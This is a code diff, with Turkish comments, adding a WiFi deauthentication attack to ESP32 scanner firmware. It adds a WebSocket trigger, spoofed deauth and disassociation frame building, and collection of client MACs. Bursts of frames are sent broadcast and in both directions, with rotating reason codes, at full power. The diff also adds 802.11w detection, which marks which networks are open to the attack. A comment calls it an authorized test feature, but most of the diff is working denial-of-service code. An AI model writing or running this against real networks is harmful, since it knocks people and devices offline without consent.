@@ -132,6 +132,8 @@ struct FoundNetwork {
   char ssid[33];
   uint8_t channel;
   int8_t rssi;
+  uint8_t auth;     // wifi_auth_mode_t: 0=açık 3=WPA2 6=WPA3 7=WPA2/WPA3 ...
+  uint8_t pmf;      // 802.11w: 0=yok/bilinmiyor 1=destekli (MFPC) 2=zorunlu (MFPR)
   uint32_t lastSeen;
   // Paket geri çağrısının yazdığı sayaçlar (trafficMux ile korunur)
   uint32_t newPackets, newBeacons;
@@ -162,6 +164,28 @@ int64_t clockOffset = 0;                // Unix zamanı - çalışma süresi (sa
 volatile uint32_t receivedClock = 0;    // Tarayıcının gönderdiği, henüz işlenmemiş saat
 Preferences storage;
 TaskHandle_t mainTask = NULL;
+
+// ── WiFi Deauthentication (yetkili test ortamı için) ──
+// Seçilen ağın BSSID'sine broadcast deauth çerçevesi gönderir. Tek radyo, tek kanal.
+#define DEAUTH_REASON 7              // Class-3 frame from nonassociated STA
+volatile bool deauthRunning = false;
+volatile int deauthRequest = 0;      // 0 yok, 1 başlat, 2 durdur (WS görevinden loop()'a)
+uint8_t deauthReqBssid[6];           // deauthRequest==1 için istenen hedef
+uint8_t deauthBssid[6];              // çalışan hedef
+uint8_t deauthChannel = 0;
+uint32_t deauthPackets = 0;
+uint32_t deauthStartTime = 0;
+TaskHandle_t deauthTaskHandle = NULL;
+#define DEAUTH_BURST 16           // Tür başına art arda gönderilecek çerçeve sayısı
+#define DEAUTH_MAX_TARGETS 24     // Unicast için en fazla yakalanacak istemci
+uint8_t deauthTargetMacs[DEAUTH_MAX_TARGETS][6];  // deauthMux ile korunur
+volatile int deauthTargetCount = 0;
+portMUX_TYPE deauthMux = portMUX_INITIALIZER_UNLOCKED;
+volatile uint32_t deauthPps = 0;  // Saniyedeki paket hızı (görüntüleme için)
+// AP artık kapatılmaz: saldırı başında kendi AP'si hedef kanala taşınır (deauthTask),
+// böylece dashboard kısa bir kopmadan sonra aynı SSID'ye döner ve "durdur" ulaşır.
+// Süre sınırı yine de güvenlik için durur: timeout olmasa saldırı sonsuza kalır.
+const uint32_t DEAUTH_DURATION_MS = 45000;
 
 // ── nRF24 ──
 
@@ -350,16 +374,28 @@ void onWsEvent(AsyncWebSocket* server, AsyncWebSocketClient* client,
   } else if (type == WS_EVT_DISCONNECT) {
     Serial.printf("WebSocket istemci ayrıldı: #%u\n", client->id());
   } else if (type == WS_EVT_DATA) {
-    // Tek geçerli mesaj "T<unix zamanı>": ESP32'nin saati yok, tarayıcıdan öğrenir
     AwsFrameInfo* info = (AwsFrameInfo*)arg;
     if (!info->final || info->index != 0 || info->len != len || info->opcode != WS_TEXT) return;
-    if (len < 2 || len > 11 || data[0] != 'T') return;
-    uint32_t value = 0;
-    for (size_t i = 1; i < len; i++) {
-      if (data[i] < '0' || data[i] > '9') return;
-      value = value * 10 + (data[i] - '0');
+    if (len < 1) return;
+
+    if (data[0] == 'T') {
+      // "T<unix zamanı>": ESP32'nin saati yok, tarayıcıdan öğrenir
+      if (len < 2 || len > 11) return;
+      uint32_t value = 0;
+      for (size_t i = 1; i < len; i++) {
+        if (data[i] < '0' || data[i] > '9') return;
+        value = value * 10 + (data[i] - '0');
+      }
+      if (value > 1700000000UL) receivedClock = value;
+    } else if (data[0] == 'D' && len == 13) {
+      // "D<12 hane hex BSSID>": deauth başlat. Ağır iş loop()'ta yapılır.
+      uint8_t bssid[6];
+      if (!parseHex6(data + 1, bssid)) return;
+      memcpy(deauthReqBssid, bssid, 6);
+      deauthRequest = 1;
+    } else if (data[0] == 'X' && len == 1) {
+      deauthRequest = 2;  // deauth durdur
     }
-    if (value > 1700000000UL) receivedClock = value;
   }
 }
 
@@ -377,6 +413,19 @@ size_t buildJson(char* buffer, size_t size, float rate) {
   doc["scanning"] = (bool)scanning;
   doc["rate"] = roundf(rate * 10) / 10;
   doc["apChannel"] = homeChannel;  // WiFi.channel() ziyaret sırasında başka kanalı gösterir
+  doc["deauthRunning"] = (bool)deauthRunning;
+  if (deauthRunning) {
+    doc["deauthPackets"] = deauthPackets;
+    doc["deauthSeconds"] = (millis() - deauthStartTime) / 1000;
+    doc["deauthChannel"] = deauthChannel;
+    doc["deauthPps"] = deauthPps;
+    doc["deauthTargets"] = deauthTargetCount;
+    char b[13];
+    snprintf(b, sizeof(b), "%02X%02X%02X%02X%02X%02X",
+      deauthBssid[0], deauthBssid[1], deauthBssid[2],
+      deauthBssid[3], deauthBssid[4], deauthBssid[5]);
+    doc["deauthBssid"] = b;
+  }
   // 0 = SPI yanıtı yok, 1 = çalışıyor, 2 = sağır
   JsonArray mods = doc["modules"].to<JsonArray>();
   for (int i = 0; i < NUM_RADIOS; i++) mods.add(moduleState(modules[i]));
@@ -478,6 +527,38 @@ int activeClients(const FoundNetwork& n) {
   return count;
 }
 
+// RSN bilgi elemanından (IE 48) 802.11w durumunu okur: 0 yok, 1 destekli (MFPC),
+// 2 zorunlu (MFPR). ie, RSN IE'nin verisini (id/len sonrası) ve uzunluğunu gösterir.
+int rsnPmf(const uint8_t* ie, int len) {
+  int p = 0;
+  if (p + 2 > len) return 0; p += 2;            // sürüm
+  if (p + 4 > len) return 0; p += 4;            // grup şifresi
+  if (p + 2 > len) return 0;
+  int pc = ie[p] | (ie[p + 1] << 8); p += 2;    // pairwise sayısı
+  if (p + 4 * pc > len) return 0; p += 4 * pc;
+  if (p + 2 > len) return 0;
+  int ac = ie[p] | (ie[p + 1] << 8); p += 2;    // AKM sayısı
+  if (p + 4 * ac > len) return 0; p += 4 * ac;
+  if (p + 2 > len) return 0;
+  int cap = ie[p] | (ie[p + 1] << 8);           // RSN Capabilities
+  if (cap & 0x0040) return 2;                   // bit6 MFPR = zorunlu
+  if (cap & 0x0080) return 1;                   // bit7 MFPC = destekli
+  return 0;
+}
+
+// Beacon/probe-response gövdesindeki etiketli alanları gezer, RSN IE'yi bulur.
+// frame: 802.11 çerçevesi, length: sig_len. RSN IE yoksa (WPA/WEP/açık) 0 döner.
+int beaconPmf(const uint8_t* frame, int length) {
+  int pos = 36;  // 24 bayt başlık + 12 bayt sabit (timestamp, interval, cap)
+  while (pos + 2 <= length) {
+    int id = frame[pos], l = frame[pos + 1];
+    if (pos + 2 + l > length) break;
+    if (id == 48) return rsnPmf(frame + pos + 2, l);
+    pos += 2 + l;
+  }
+  return 0;
+}
+
 // Sadece 802.11 başlığındaki adres alanlarına bakılır. Paket içeriği ve cihaz
 // adresleri saklanmaz. WiFi görevinde çalışır, kısa kalmalı.
 //
@@ -520,6 +601,31 @@ void onPacket(void* buf, wifi_promiscuous_pkt_type_t type) {
   }
 
   uint32_t now = millis();
+
+  // Deauth çalışıyorsa hedef ağın istemcilerini topla: unicast saldırı için gerçek MAC gerekir
+  if (deauthRunning) {
+    bool direct = bssid && memcmp(deauthBssid, bssid, 6) == 0;
+    bool alt = !direct && altBssid && memcmp(deauthBssid, altBssid, 6) == 0;
+    if (direct || alt) {
+      const uint8_t* client = direct ? clientIfBssid : clientIfAlt;
+      if (client && !(client[0] & 0x01) && memcmp(client, deauthBssid, 6) != 0) {
+        portENTER_CRITICAL(&deauthMux);
+        bool known = false;
+        for (int i = 0; i < deauthTargetCount; i++) {
+          if (memcmp(deauthTargetMacs[i], client, 6) == 0) { known = true; break; }
+        }
+        if (!known && deauthTargetCount < DEAUTH_MAX_TARGETS) {
+          memcpy(deauthTargetMacs[deauthTargetCount], client, 6);
+          deauthTargetCount++;
+        }
+        portEXIT_CRITICAL(&deauthMux);
+      }
+    }
+  }
+
+  // Beacon ise PMF (802.11w) durumunu kilit dışında çöz, sonra ağa yaz
+  int pmf = (type == WIFI_PKT_MGMT && frame[0] == 0x80 && length >= 36) ? beaconPmf(frame, length) : -1;
+
   portENTER_CRITICAL(&trafficMux);
   for (int i = 0; i < networkCount; i++) {
     FoundNetwork& n = networks[i];
@@ -530,10 +636,164 @@ void onPacket(void* buf, wifi_promiscuous_pkt_type_t type) {
     const uint8_t* clientAddress = direct ? clientIfBssid : clientIfAlt;
     if (clientAddress) countClient(n, clientAddress, now);
     n.newPackets++;
-    if (frame[0] == 0x80) n.newBeacons++;
+    if (frame[0] == 0x80) {
+      n.newBeacons++;
+      if (pmf >= 0) n.pmf = pmf;
+    }
     break;
   }
   portEXIT_CRITICAL(&trafficMux);
+}
+
+// ── Deauth fonksiyonları ──
+
+// 12 haneli hex'i 6 bayt BSSID'ye çevirir. Hatalı karakterde false döner.
+int hexDigit(uint8_t c) {
+  if (c >= '0' && c <= '9') return c - '0';
+  if (c >= 'a' && c <= 'f') return c - 'a' + 10;
+  if (c >= 'A' && c <= 'F') return c - 'A' + 10;
+  return -1;
+}
+bool parseHex6(const uint8_t* text, uint8_t* out) {
+  for (int i = 0; i < 6; i++) {
+    int hi = hexDigit(text[i * 2]), lo = hexDigit(text[i * 2 + 1]);
+    if (hi < 0 || lo < 0) return false;
+    out[i] = (hi << 4) | lo;
+  }
+  return true;
+}
+
+// 26 baytlık 802.11 yönetim çerçevesi (deauth ya da disassoc). Standart ofsetler:
+// FC[0-1] duration[2-3] DA[4-9] SA[10-15] BSSID[16-21] seq[22-23] reason[24-25]
+// seq alanı kasıtlı olarak sıfır bırakılır: esp_wifi_80211_tx'in en_sys_seq=true
+// çağrısı sürücünün kendi sayacından gerçek bir sıra no yazar. Sabit seq=0 ile
+// giden çerçeveleri alıcılar "zaten görülmüş" sayıp sessizce eler.
+void buildMgmtFrame(uint8_t* buf, uint8_t subtype, const uint8_t* da, const uint8_t* sa, const uint8_t* bssid, uint8_t reason) {
+  memset(buf, 0, 26);
+  buf[0] = subtype;                 // FC: tip=yönetim (bit0-1=00); alt tip 0xC0=deauth, 0xA0=disassoc
+  memcpy(buf + 4, da, 6);           // DA: alıcı
+  memcpy(buf + 10, sa, 6);          // SA: sahte gönderici
+  memcpy(buf + 16, bssid, 6);       // BSSID
+  buf[24] = reason;                 // reason kodu
+}
+
+// Tek görev, tek kanal. Broadcast + yakalanan her istemciye hem deauth hem
+// disassoc gönderir (modern cihazlar broadcast'i çoğu zaman yok sayar, bazıları
+// da sadece disassoc'a tepki verir). deauthRunning false olunca kendini siler.
+void deauthTask(void*) {
+  const uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+  uint8_t deauthBuf[26], disassocBuf[26];
+  uint8_t targets[DEAUTH_MAX_TARGETS][6];
+  uint32_t lastPrintSec = (uint32_t)-1;
+  // AP'yi kapatmak yerine hedef kanala taşı: softAP(...,ch) kanalı istemci bağlıyken
+  // de değiştirir (esp_wifi_set_channel'in ESP_FAIL sorunu yaşanmaz). Dashboard kısa
+  // süre düşer, aynı SSID'ye yeni kanaldan kendiliğinden döner; "durdur" yine ulaşır.
+  WiFi.softAP(AP_SSID, AP_PASS, deauthChannel);
+  WiFi.setTxPower(WIFI_POWER_19_5dBm);  // menzil için saldırı boyunca tam güç
+  uint8_t actualCh = 0; wifi_second_chan_t actualSecond;
+  esp_wifi_get_channel(&actualCh, &actualSecond);
+  Serial.printf("[deauth] AP kanal isteği %u -> gerçek %u\n", deauthChannel, actualCh);
+  if (actualCh != deauthChannel) {
+    Serial.println("[deauth] UYARI: AP hedef kanala geçemedi, paketler yanlış kanalda gidiyor!");
+  }
+
+  // Saldırıdan önce 1.5 sn yalnız dinle: istemcilerin gerçek MAC'lerini topla.
+  // onPacket, deauthRunning iken hedef ağın istemcilerini deauthTargetMacs'e yazar.
+  uint32_t collectUntil = millis() + 1500;
+  while (deauthRunning && millis() < collectUntil) vTaskDelay(pdMS_TO_TICKS(50));
+  deauthStartTime = millis();  // 45 sn ve ekran sayacı toplama bitince başlar
+
+  // Sürücüler reason koduna farklı tepki verebilir; her turda değiştirerek
+  // istemcinin bir tanesini "ciddiye alma" ihtimalini artırıyoruz.
+  const uint8_t reasons[] = {1, 2, 4, 6, 7, 8};
+  const int reasonCount = sizeof(reasons) / sizeof(reasons[0]);
+  int reasonIdx = 0;
+
+  while (deauthRunning && millis() - deauthStartTime < DEAUTH_DURATION_MS) {
+    int n;
+    portENTER_CRITICAL(&deauthMux);
+    n = deauthTargetCount;
+    memcpy(targets, deauthTargetMacs, n * 6);
+    portEXIT_CRITICAL(&deauthMux);
+    uint8_t reason = reasons[reasonIdx];
+    reasonIdx = (reasonIdx + 1) % reasonCount;
+
+    buildMgmtFrame(deauthBuf, 0xC0, broadcast, deauthBssid, deauthBssid, reason);
+    buildMgmtFrame(disassocBuf, 0xA0, broadcast, deauthBssid, deauthBssid, reason);
+    for (int b = 0; b < DEAUTH_BURST; b++) {
+      esp_wifi_80211_tx(WIFI_IF_STA, deauthBuf, 26, true);
+      esp_wifi_80211_tx(WIFI_IF_STA, disassocBuf, 26, true);
+      deauthPackets += 2;
+    }
+    for (int t = 0; t < n; t++) {
+      // Her iki yönde de gönder: AP->istemci (istemci düşsün) ve istemci->AP
+      // (sahte gönderici; bazı AP'ler bunu da işleyip istemciyi kendi tarafından düşürür)
+      buildMgmtFrame(deauthBuf, 0xC0, targets[t], deauthBssid, deauthBssid, reason);
+      buildMgmtFrame(disassocBuf, 0xA0, targets[t], deauthBssid, deauthBssid, reason);
+      for (int b = 0; b < DEAUTH_BURST; b++) {
+        esp_wifi_80211_tx(WIFI_IF_STA, deauthBuf, 26, true);
+        esp_wifi_80211_tx(WIFI_IF_STA, disassocBuf, 26, true);
+        deauthPackets += 2;
+      }
+      buildMgmtFrame(deauthBuf, 0xC0, deauthBssid, targets[t], deauthBssid, reason);
+      buildMgmtFrame(disassocBuf, 0xA0, deauthBssid, targets[t], deauthBssid, reason);
+      for (int b = 0; b < DEAUTH_BURST; b++) {
+        esp_wifi_80211_tx(WIFI_IF_STA, deauthBuf, 26, true);
+        esp_wifi_80211_tx(WIFI_IF_STA, disassocBuf, 26, true);
+        deauthPackets += 2;
+      }
+    }
+    uint32_t sec = (millis() - deauthStartTime) / 1000;
+    if (sec != lastPrintSec) {  // saniyede bir, WS kopsa da Seri porttan görünür
+      lastPrintSec = sec;
+      Serial.printf("[deauth %2lus] %u paket, %d unicast hedef\n", (unsigned long)sec, deauthPackets, n);
+    }
+    vTaskDelay(1);                  // ~1 ms: watchdog güvenli, web sunucu aç kalır
+  }
+
+  deauthRunning = false;
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.softAP(AP_SSID, AP_PASS, AP_CHANNEL);  // AP aynı ayarlarla yeniden açılır
+  WiFi.setTxPower(WIFI_POWER_11dBm);          // ölçüm kirliliğini azaltan güce dön
+  Serial.printf("Deauth durdu: %u paket gönderildi\n", deauthPackets);
+  deauthTaskHandle = NULL;
+  vTaskDelete(NULL);
+}
+
+void stopDeauth() {
+  if (!deauthRunning) return;
+  deauthRunning = false;
+  // Görev vTaskDelay(1)'de; en geç birkaç ms içinde çıkar ve kendini siler (bitiş
+  // mesajını ve kanal/güç geri yüklemesini deauthTask'in kendisi yapar)
+  for (int i = 0; i < 100 && deauthTaskHandle != NULL; i++) delay(2);
+}
+
+// bssid'ye uyan ağı bulup deauth başlatır. Zaten çalışıyorsa önce durdurur.
+bool startDeauth(const uint8_t* bssid) {
+  int idx = -1;
+  for (int i = 0; i < networkCount; i++)
+    if (memcmp(networks[i].bssid, bssid, 6) == 0) { idx = i; break; }
+  if (idx < 0) return false;
+
+  stopDeauth();
+  memcpy(deauthBssid, networks[idx].bssid, 6);
+  deauthChannel = networks[idx].channel;
+  deauthPackets = 0;
+  deauthStartTime = millis();
+  portENTER_CRITICAL(&deauthMux);
+  deauthTargetCount = 0;           // önceki hedefin istemcileri yeni saldırıya karışmasın
+  portEXIT_CRITICAL(&deauthMux);
+  deauthRunning = true;
+
+  WiFi.scanDelete();                // devam eden kanal taramasını bitir: kanal sabit kalsın
+  if (xTaskCreatePinnedToCore(deauthTask, "deauth", 2560, NULL, 1, &deauthTaskHandle, 0) != pdPASS) {
+    deauthRunning = false;
+    return false;
+  }
+  Serial.printf("Deauth başladı: kanal %u  BSSID %02X:%02X:%02X:%02X:%02X:%02X\n",
+    deauthChannel, deauthBssid[0], deauthBssid[1], deauthBssid[2],
+    deauthBssid[3], deauthBssid[4], deauthBssid[5]);
+  return true;
 }
 
 void startPacketCount() {
@@ -555,6 +815,7 @@ void rememberNetwork(int result) {
   copySsid(found.ssid, WiFi.SSID(result).c_str());
   found.channel = WiFi.channel(result);
   found.rssi = WiFi.RSSI(result);
+  found.auth = (uint8_t)WiFi.encryptionType(result);
   found.lastSeen = millis();
   if (found.channel < 1 || found.channel > 13) return;
 
@@ -565,6 +826,7 @@ void rememberNetwork(int result) {
     portENTER_CRITICAL(&trafficMux);
     memcpy(networks[slot].ssid, found.ssid, sizeof(found.ssid));
     networks[slot].rssi = found.rssi;
+    networks[slot].auth = found.auth;
     networks[slot].lastSeen = found.lastSeen;
     portEXIT_CRITICAL(&trafficMux);
     return;
@@ -692,8 +954,15 @@ void sendNetworks() {
   for (int i = 0; i < networkCount; i++) {
     JsonObject n = list.add<JsonObject>();
     n["ssid"] = (const char*)networks[i].ssid;
+    char bssid[13];
+    snprintf(bssid, sizeof(bssid), "%02X%02X%02X%02X%02X%02X",
+      networks[i].bssid[0], networks[i].bssid[1], networks[i].bssid[2],
+      networks[i].bssid[3], networks[i].bssid[4], networks[i].bssid[5]);
+    n["bssid"] = bssid;
     n["ch"] = networks[i].channel;
     n["rssi"] = networks[i].rssi;
+    n["sec"] = networks[i].auth;
+    n["pmf"] = networks[i].pmf;
     n["pps"] = roundf(trafficPerSecond(networks[i]) * 10) / 10;
     n["beacons"] = roundf(perSecond(networks[i].beacons, networks[i].channel) * 10) / 10;
     n["total"] = networks[i].totalPackets;
@@ -954,7 +1223,7 @@ void setup() {
 
 void loop() {
   static char buffer[1024];
-  static uint32_t lastSend = 0, lastStatus = 0, lastFrames = 0;
+  static uint32_t lastSend = 0, lastStatus = 0, lastFrames = 0, lastDeauthPackets = 0;
   static float rate = 0;
 
   // Yeni kare gelince uyan; gelmese de butonu okumak için 20 ms'de bir dön
@@ -962,14 +1231,25 @@ void loop() {
   handleButton();
   applyClock();
   if (newFrame) recordHistory();
-  updateNetworks();
-  updateTraffic();
+
+  // Deauth istekleri WS görevinden gelir; ağır işi burada yap
+  if (deauthRequest == 1) { deauthRequest = 0; startDeauth(deauthReqBssid); }
+  else if (deauthRequest == 2) { deauthRequest = 0; stopDeauth(); }
+
+  // Deauth çalışırken WiFi kanalı sabit kalmalı; ağ taraması kanal değiştirmesin
+  if (!deauthRunning) {
+    updateNetworks();
+    updateTraffic();
+  }
 
   uint32_t now = millis();
   if (now - lastStatus >= STATUS_INTERVAL_MS) {
     uint32_t frames = frameCount;
     rate = (frames - lastFrames) * 1000.0f / (now - lastStatus);
     lastFrames = frames;
+    uint32_t dp = deauthPackets;
+    deauthPps = deauthRunning ? (dp - lastDeauthPackets) * 1000UL / (now - lastStatus) : 0;
+    lastDeauthPackets = dp;
     lastStatus = now;
     Serial.printf("[%lus] %.1f kare/sn, modüller %d%d%d%d, istemci %u, boş RAM %u\n",
                   (unsigned long)(now / 1000), rate,
